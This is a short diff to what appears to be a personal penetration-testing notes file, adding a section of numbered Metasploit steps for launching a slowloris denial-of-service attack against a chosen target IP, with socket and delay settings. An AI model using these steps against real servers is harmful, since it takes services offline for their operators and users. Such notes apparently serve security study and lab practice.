@@ -23,4 +23,13 @@ P E N ---- T E S T E R
 6 PRESENTATION - WMV , JPEG , MOV
 7 APPLICATION - HTTP , SMTP 
 ```
-### SUBNETTING PART 1 
+### dos atack 
+'''
+1 "msfconsole"
+2 "slowloris"
+3 "use 0"
+4 optional "show options"
+5 "set rhost IP "
+6 "set sockets ? "
+7 "set delay ? " 
+'''
